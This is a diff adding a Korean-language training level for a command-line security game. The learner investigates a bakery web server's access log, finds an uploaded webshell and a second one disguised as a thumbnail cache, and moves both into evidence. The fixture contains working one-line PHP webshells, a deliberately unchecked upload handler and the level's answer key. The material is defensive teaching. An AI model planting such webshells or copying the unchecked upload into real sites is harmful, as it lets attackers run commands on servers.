@@ -1,0 +1,121 @@
+title: 사진첩 속의 손님
+order: 1
+minutes: 8
+briefing: |
+  빵집 서버에 누가 **웹셸**을 심었다. 주소로 부르기만 하면 서버가 대신 명령을 돌려 주는 파일이지.
+  접속 기록은 ~/access.log, 웹 폴더는 /var/www/shop이다. 기록에 안 남은 것이 하나 더 있다.
+  파일 이름은 ~/shell.txt, 올린 IP는 ~/ip.txt, 둘째의 경로는 ~/hidden.txt에. 그리고 지우지 말고 ~/evidence로 옮겨라.
+user: rookie
+cwd: /home/rookie
+groups:
+  - { name: rookie, gid: 1000 }
+users:
+  - { name: rookie, uid: 1000, gid: 1000 }
+files:
+  - { path: /home/rookie, dir: true }
+  - { path: /home/rookie/evidence, dir: true }
+  - path: /home/rookie/access.log
+    content: |
+      192.0.2.14 - - [09/Dec/2026:02:01:11 +0900] "GET / HTTP/1.1" 200 1043
+      192.0.2.14 - - [09/Dec/2026:02:01:12 +0900] "GET /uploads/bread.jpg HTTP/1.1" 200 5120
+      198.51.100.23 - - [09/Dec/2026:02:14:03 +0900] "GET /login.php HTTP/1.1" 200 512
+      203.0.113.50 - - [09/Dec/2026:02:41:07 +0900] "POST /upload.php HTTP/1.1" 200 88
+      192.0.2.77 - - [09/Dec/2026:02:41:15 +0900] "GET /uploads/cake.jpg HTTP/1.1" 200 4096
+      203.0.113.50 - - [09/Dec/2026:02:41:19 +0900] "GET /uploads/avatar.php?cmd=id HTTP/1.1" 200 64
+      203.0.113.50 - - [09/Dec/2026:02:42:02 +0900] "GET /uploads/avatar.php?cmd=ls+/var/www HTTP/1.1" 200 312
+      192.0.2.14 - - [09/Dec/2026:02:45:40 +0900] "GET /index.php HTTP/1.1" 200 1043
+  - { path: /var/www, dir: true }
+  - { path: /var/www/shop, dir: true }
+  - { path: /var/www/shop/uploads, dir: true }
+  - { path: /var/www/shop/assets, dir: true }
+  - path: /var/www/shop/index.php
+    content: |
+      <?php echo "동네 빵집"; ?>
+  - path: /var/www/shop/login.php
+    content: |
+      <?php check_password($_POST['id'], $_POST['pw']); ?>
+  - path: /var/www/shop/upload.php
+    content: |
+      <?php
+      // 확장자를 확인하지 않고 그대로 저장한다
+      move_uploaded_file($_FILES['f']['tmp_name'], 'uploads/' . $_FILES['f']['name']);
+      ?>
+  - { path: /var/www/shop/uploads/bread.jpg, content: "(사진 데이터)\n" }
+  - { path: /var/www/shop/uploads/cake.jpg, content: "(사진 데이터)\n" }
+  - path: /var/www/shop/uploads/avatar.php
+    content: |
+      <?php system($_GET['cmd']); ?>
+  - path: /var/www/shop/assets/.thumb.php
+    content: |
+      <?php /* thumbnail cache */ system($_POST['t']); ?>
+goals:
+  - id: name
+    text: "올려 놓고 불러 쓴 웹셸의 파일 이름을 ~/shell.txt에 적기"
+    check: { type: file_text, path: /home/rookie/shell.txt, equals: "avatar.php" }
+    hint:
+      direction: "올린 뒤에는 불러야 한다. `POST /upload.php` 다음에 **같은 IP**가 무엇을 요청했는지 봐라."
+      command: "`grep 낱말 access.log`로 좁히고 이름만 `echo`로 적는다."
+      answer:
+        - "grep 203.0.113.50 access.log"
+        - "echo avatar.php > shell.txt"
+  - id: ip
+    text: "그 파일을 올린 IP를 ~/ip.txt에 적기"
+    check: { type: file_text, path: /home/rookie/ip.txt, equals: "203.0.113.50" }
+    hint:
+      direction: "올리기는 `POST`다. 누가 `upload.php`에 보냈나?"
+      command: "`grep POST access.log`"
+      answer:
+        - "grep POST access.log"
+        - "echo 203.0.113.50 > ip.txt"
+  - id: hidden
+    text: "기록에 안 보이는 둘째 웹셸의 전체 경로를 ~/hidden.txt에 적기"
+    check:
+      { type: file_text, path: /home/rookie/hidden.txt, equals: "/var/www/shop/assets/.thumb.php" }
+    hint:
+      direction: "이름은 속여도 하는 일은 같다. 첫 웹셸을 열어 보고, 같은 글자가 든 파일을 웹 폴더에서 통째로 뒤져라."
+      command: "`grep -rl '낱말(' 폴더` — `-l`은 파일 이름만 보여 준다."
+      answer:
+        - "grep -rl 'system(' /var/www/shop"
+        - "echo /var/www/shop/assets/.thumb.php > hidden.txt"
+  - id: move
+    text: "웹셸 두 개를 이름 그대로 ~/evidence로 옮기기 (지우지 않는다)"
+    required_files:
+      - /var/www/shop/uploads/avatar.php
+      - /var/www/shop/assets/.thumb.php
+    check:
+      type: all
+      checks:
+        - { type: missing, path: /var/www/shop/uploads/avatar.php }
+        - { type: missing, path: /var/www/shop/assets/.thumb.php }
+        - { type: file_exists, path: /home/rookie/evidence/avatar.php }
+        - { type: file_exists, path: /home/rookie/evidence/.thumb.php }
+    hint:
+      direction: "웹 폴더에서 빠지면 주소로 못 부른다. 지우면 누가 무엇을 했는지 보여 줄 것이 사라진다."
+      command: "`mv 파일 폴더/`"
+      answer:
+        - "mv /var/www/shop/uploads/avatar.php evidence/"
+        - "mv /var/www/shop/assets/.thumb.php evidence/"
+mistakes:
+  - { command: "rm", line: "지우면 증거도 같이 사라진다. `mv`로 옮겨라, 애송이." }
+  - { command: "chmod", arg: "+x", line: "웹셸에 실행 권한을 주다니. 친절하기도 하지. 옮겨라." }
+nudge: "파일 하나 못 찾고 빵 냄새만 맡을 건가? 힌트를 열어라."
+success:
+  line: "후훗, 사진첩에 숨은 손님 둘을 다 끌어냈군. 지우지 않은 건 더 잘했다."
+  assisted: "`grep -rl`까지 짚어 줬다. **이름이 아니라 내용**으로 찾는 거다."
+  explain:
+    - "`upload.php`가 확장자를 확인하지 않아 `.php` 파일이 사진 폴더에 올라갔고, 주소로 부르자 서버가 명령을 돌렸다."
+    - "기록은 **불린 것**만 보여 준다. 아직 안 불린 웹셸은 웹 폴더의 내용을 뒤져야 나온다."
+    - "옮겨서 막고 증거를 남겼다. 근본 해결은 확장자 허용 목록과 올린 폴더에서의 실행 금지다."
+cards:
+  - id: server-webshell
+    title: "웹셸 찾기"
+    command: "grep -rl 'system(' /var/www"
+    figure:
+      - { text: "grep", label: "글자 찾기" }
+      - { text: "-rl", label: "폴더 속, 이름만" }
+      - { text: "'system('", label: "명령을 돌리는 말", accent: true }
+      - { text: "/var/www", label: "웹 폴더" }
+    body: |
+      **원리** 올린 파일이 서버에서 실행되면 주소 하나로 명령을 내린다. **탐지** 웹 폴더의 새 파일, 접속 기록의 `POST` 뒤 낯선 `.php`.
+      **방어** 확장자 허용 목록, 업로드 폴더 실행 금지. 허락받은 서버에서만 뒤진다.
+    more: server-webshell
